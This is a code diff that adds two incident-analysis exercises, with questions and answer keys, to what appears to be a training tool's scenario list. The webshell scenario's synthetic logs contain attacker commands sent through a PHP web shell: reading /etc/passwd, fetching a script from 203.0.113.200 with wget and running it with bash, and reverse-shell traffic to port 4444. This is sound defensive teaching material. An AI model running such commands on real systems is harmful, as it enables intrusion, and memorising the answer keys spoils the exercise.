@@ -47,6 +47,56 @@ export const SCENARIOS = [
   ]
  },
  {
+  "id": "webshell",
+  "title": "Web shell on a store",
+  "level": "Advanced",
+  "blurb": "A vulnerable upload plugin leads to a PHP web shell, a download, a cron job, and a reverse shell on port 4444.",
+  "text": "192.0.2.41 - - [08/Dec/2026:14:00:00 +0000] \"GET /wp-content/themes/store/style.css HTTP/1.1\" 200 16058 \"-\" \"Mozilla/5.0 (Windows NT 10.0)\"\n192.0.2.41 - - [08/Dec/2026:14:00:25 +0000] \"GET /wp-content/themes/store/style.css HTTP/1.1\" 200 7022 \"-\" \"Mozilla/5.0 (Windows NT 10.0)\"\n192.0.2.40 - - [08/Dec/2026:14:00:50 +0000] \"GET /wp-content/themes/store/style.css HTTP/1.1\" 200 16389 \"-\" \"Mozilla/5.0 (Windows NT 10.0)\"\n10.20.0.9 - - [08/Dec/2026:14:01:15 +0000] \"GET /wp-content/themes/store/style.css HTTP/1.1\" 200 6900 \"-\" \"Mozilla/5.0 (Windows NT 10.0)\"\n192.0.2.40 - - [08/Dec/2026:14:01:40 +0000] \"GET /cart HTTP/1.1\" 200 10741 \"-\" \"Mozilla/5.0 (Windows NT 10.0)\"\n192.0.2.40 - - [08/Dec/2026:14:02:05 +0000] \"GET / HTTP/1.1\" 200 18451 \"-\" \"Mozilla/5.0 (Windows NT 10.0)\"\n10.20.0.9 - - [08/Dec/2026:14:02:30 +0000] \"GET / HTTP/1.1\" 200 13781 \"-\" \"Mozilla/5.0 (Windows NT 10.0)\"\n192.0.2.41 - - [08/Dec/2026:14:02:55 +0000] \"GET /wp-content/themes/store/style.css HTTP/1.1\" 200 5960 \"-\" \"Mozilla/5.0 (Windows NT 10.0)\"\n10.20.0.9 - - [08/Dec/2026:14:03:20 +0000] \"GET / HTTP/1.1\" 200 18113 \"-\" \"Mozilla/5.0 (Windows NT 10.0)\"\n192.0.2.40 - - [08/Dec/2026:14:03:45 +0000] \"GET / HTTP/1.1\" 200 1968 \"-\" \"Mozilla/5.0 (Windows NT 10.0)\"\n192.0.2.40 - - [08/Dec/2026:14:04:10 +0000] \"GET /shop HTTP/1.1\" 200 1785 \"-\" \"Mozilla/5.0 (Windows NT 10.0)\"\n192.0.2.41 - - [08/Dec/2026:14:04:35 +0000] \"GET /shop/item/12 HTTP/1.1\" 200 15235 \"-\" \"Mozilla/5.0 (Windows NT 10.0)\"\n10.20.0.9 - - [08/Dec/2026:14:05:00 +0000] \"GET /shop HTTP/1.1\" 200 17810 \"-\" \"Mozilla/5.0 (Windows NT 10.0)\"\n192.0.2.40 - - [08/Dec/2026:14:05:25 +0000] \"GET /shop/item/12 HTTP/1.1\" 200 17176 \"-\" \"Mozilla/5.0 (Windows NT 10.0)\"\n198.51.100.88 - - [08/Dec/2026:14:06:00 +0000] \"GET /wp-login.php HTTP/1.1\" 200 318 \"-\" \"python-requests/2.31\"\n198.51.100.88 - - [08/Dec/2026:14:06:04 +0000] \"GET /xmlrpc.php HTTP/1.1\" 404 3013 \"-\" \"python-requests/2.31\"\n198.51.100.88 - - [08/Dec/2026:14:06:08 +0000] \"GET /wp-json/wp/v2/users HTTP/1.1\" 200 648 \"-\" \"python-requests/2.31\"\n198.51.100.88 - - [08/Dec/2026:14:06:12 +0000] \"GET /wp-content/plugins/easy-upload/readme.txt HTTP/1.1\" 200 2173 \"-\" \"python-requests/2.31\"\n198.51.100.88 - - [08/Dec/2026:14:06:16 +0000] \"GET /wp-content/plugins/easy-upload/upload.php HTTP/1.1\" 200 2982 \"-\" \"python-requests/2.31\"\n198.51.100.88 - - [08/Dec/2026:14:06:30 +0000] \"POST /wp-content/plugins/easy-upload/upload.php HTTP/1.1\" 200 64 \"-\" \"python-requests/2.31\"\n198.51.100.88 - - [08/Dec/2026:14:07:00 +0000] \"GET /wp-content/uploads/2026/12/thumb.php?cmd=id HTTP/1.1\" 200 324 \"-\" \"python-requests/2.31\"\n198.51.100.88 - - [08/Dec/2026:14:07:15 +0000] \"GET /wp-content/uploads/2026/12/thumb.php?cmd=uname%20-a HTTP/1.1\" 200 456 \"-\" \"python-requests/2.31\"\n198.51.100.88 - - [08/Dec/2026:14:07:30 +0000] \"GET /wp-content/uploads/2026/12/thumb.php?cmd=cat%20/etc/passwd HTTP/1.1\" 200 604 \"-\" \"python-requests/2.31\"\n2026-12-08T14:07:40Z shop-01 sudo: www-data : user NOT in sudoers ; TTY=unknown ; PWD=/var/www ; USER=root ; COMMAND=/bin/bash\n198.51.100.88 - - [08/Dec/2026:14:07:45 +0000] \"GET /wp-content/uploads/2026/12/thumb.php?cmd=wget%20http://203.0.113.200/k.sh%20-O%20/tmp/k.sh HTTP/1.1\" 200 900 \"-\" \"python-requests/2.31\"\n198.51.100.88 - - [08/Dec/2026:14:08:00 +0000] \"GET /wp-content/uploads/2026/12/thumb.php?cmd=bash%20/tmp/k.sh HTTP/1.1\" 200 125 \"-\" \"python-requests/2.31\"\n2026-12-08T14:08:20Z shop-01 CRON[3311]: (www-data) CMD (/tmp/k.sh >/dev/null 2>&1)\n2026-12-08T14:09:00Z fw-01 kernel: [UFW ALLOW] IN= OUT=eth0 SRC=10.20.0.5 DST=203.0.113.200 PROTO=TCP SPT=51000 DPT=4444\n2026-12-08T14:09:20Z fw-01 kernel: [UFW ALLOW] IN= OUT=eth0 SRC=10.20.0.5 DST=203.0.113.200 PROTO=TCP SPT=51001 DPT=4444\n2026-12-08T14:09:40Z fw-01 kernel: [UFW ALLOW] IN= OUT=eth0 SRC=10.20.0.5 DST=203.0.113.200 PROTO=TCP SPT=51002 DPT=4444\n2026-12-08T14:10:00Z fw-01 kernel: [UFW ALLOW] IN= OUT=eth0 SRC=10.20.0.5 DST=203.0.113.200 PROTO=TCP SPT=51003 DPT=4444\n2026-12-08T14:10:20Z fw-01 kernel: [UFW ALLOW] IN= OUT=eth0 SRC=10.20.0.5 DST=203.0.113.200 PROTO=TCP SPT=51004 DPT=4444\n2026-12-08T14:10:40Z fw-01 kernel: [UFW ALLOW] IN= OUT=eth0 SRC=10.20.0.5 DST=203.0.113.200 PROTO=TCP SPT=51005 DPT=4444",
+  "questions": [
+   {
+    "q": "What file name is the web shell?",
+    "a": "thumb.php"
+   },
+   {
+    "q": "Which IP served the second-stage script?",
+    "a": "203.0.113.200"
+   },
+   {
+    "q": "Which local account ran the attacker commands?",
+    "a": "www-data"
+   },
+   {
+    "q": "Which destination port did the reverse shell use?",
+    "a": "4444"
+   }
+  ]
+ },
+ {
+  "id": "creds",
+  "title": "Stolen VPN credentials",
+  "level": "Intermediate",
+  "blurb": "JSON identity logs. A familiar employee signs in from an unfamiliar place at 2 a.m. Spot the difference from their normal pattern.",
+  "text": "{\"@timestamp\":\"2026-12-07T08:44:00Z\",\"event\":{\"action\":\"vpn-login\",\"outcome\":\"success\"},\"source\":{\"ip\":\"10.8.1.40\"},\"user\":{\"name\":\"lee.w\"},\"service\":\"vpn\"}\n{\"@timestamp\":\"2026-12-07T08:46:00Z\",\"event\":{\"action\":\"vpn-login\",\"outcome\":\"success\"},\"source\":{\"ip\":\"10.8.1.21\"},\"user\":{\"name\":\"maria.k\"},\"service\":\"vpn\"}\n{\"@timestamp\":\"2026-12-07T08:50:00Z\",\"event\":{\"action\":\"vpn-login\",\"outcome\":\"success\"},\"source\":{\"ip\":\"10.8.1.34\"},\"user\":{\"name\":\"omar.s\"},\"service\":\"vpn\"}\n{\"@timestamp\":\"2026-12-08T08:31:00Z\",\"event\":{\"action\":\"vpn-login\",\"outcome\":\"success\"},\"source\":{\"ip\":\"10.8.1.40\"},\"user\":{\"name\":\"lee.w\"},\"service\":\"vpn\"}\n{\"@timestamp\":\"2026-12-08T08:48:00Z\",\"event\":{\"action\":\"vpn-login\",\"outcome\":\"success\"},\"source\":{\"ip\":\"10.8.1.34\"},\"user\":{\"name\":\"omar.s\"},\"service\":\"vpn\"}\n{\"@timestamp\":\"2026-12-08T09:02:00Z\",\"event\":{\"action\":\"vpn-login\",\"outcome\":\"success\"},\"source\":{\"ip\":\"10.8.1.21\"},\"user\":{\"name\":\"maria.k\"},\"service\":\"vpn\"}\n{\"@timestamp\":\"2026-12-09T08:34:00Z\",\"event\":{\"action\":\"vpn-login\",\"outcome\":\"success\"},\"source\":{\"ip\":\"10.8.1.21\"},\"user\":{\"name\":\"maria.k\"},\"service\":\"vpn\"}\n{\"@timestamp\":\"2026-12-09T08:36:00Z\",\"event\":{\"action\":\"vpn-login\",\"outcome\":\"success\"},\"source\":{\"ip\":\"10.8.1.40\"},\"user\":{\"name\":\"lee.w\"},\"service\":\"vpn\"}\n{\"@timestamp\":\"2026-12-09T09:06:00Z\",\"event\":{\"action\":\"vpn-login\",\"outcome\":\"success\"},\"source\":{\"ip\":\"10.8.1.34\"},\"user\":{\"name\":\"omar.s\"},\"service\":\"vpn\"}\n{\"@timestamp\":\"2026-12-10T02:14:00Z\",\"event\":{\"action\":\"vpn-login\",\"outcome\":\"failure\"},\"source\":{\"ip\":\"203.0.113.155\"},\"user\":{\"name\":\"omar.s\"},\"service\":\"vpn\"}\n{\"@timestamp\":\"2026-12-10T02:14:20Z\",\"event\":{\"action\":\"vpn-login\",\"outcome\":\"failure\"},\"source\":{\"ip\":\"203.0.113.155\"},\"user\":{\"name\":\"omar.s\"},\"service\":\"vpn\"}\n{\"@timestamp\":\"2026-12-10T02:14:55Z\",\"event\":{\"action\":\"vpn-login\",\"outcome\":\"success\"},\"source\":{\"ip\":\"203.0.113.155\"},\"user\":{\"name\":\"omar.s\"},\"service\":\"vpn\"}\n{\"@timestamp\":\"2026-12-10T02:17:00Z\",\"event\":{\"action\":\"mfa-device-registered\",\"outcome\":\"success\"},\"source\":{\"ip\":\"203.0.113.155\"},\"user\":{\"name\":\"omar.s\"},\"service\":\"vpn\",\"device\":\"unknown-android\"}\n{\"@timestamp\":\"2026-12-10T02:23:00Z\",\"event\":{\"action\":\"file-share-download\",\"outcome\":\"success\"},\"source\":{\"ip\":\"203.0.113.155\"},\"user\":{\"name\":\"omar.s\"},\"service\":\"vpn\",\"url\":{\"path\":\"/finance/payroll-2026.xlsx\"}}\n{\"@timestamp\":\"2026-12-10T02:24:00Z\",\"event\":{\"action\":\"file-share-download\",\"outcome\":\"success\"},\"source\":{\"ip\":\"203.0.113.155\"},\"user\":{\"name\":\"omar.s\"},\"service\":\"vpn\",\"url\":{\"path\":\"/finance/vendors.csv\"}}\n{\"@timestamp\":\"2026-12-10T09:05:00Z\",\"event\":{\"action\":\"vpn-login\",\"outcome\":\"success\"},\"source\":{\"ip\":\"10.8.1.34\"},\"user\":{\"name\":\"omar.s\"},\"service\":\"vpn\"}",
+  "questions": [
+   {
+    "q": "Which account was misused?",
+    "a": "omar.s"
+   },
+   {
+    "q": "From which address?",
+    "a": "203.0.113.155"
+   },
+   {
+    "q": "What did the attacker register to keep access?",
+    "a": "mfa device"
+   },
+   {
+    "q": "Which file did they take first?",
+    "a": "/finance/payroll-2026.xlsx"
+   }
+  ]
+ },
+ {
   "id": "benign",
   "title": "Noisy but harmless",
   "level": "Beginner",
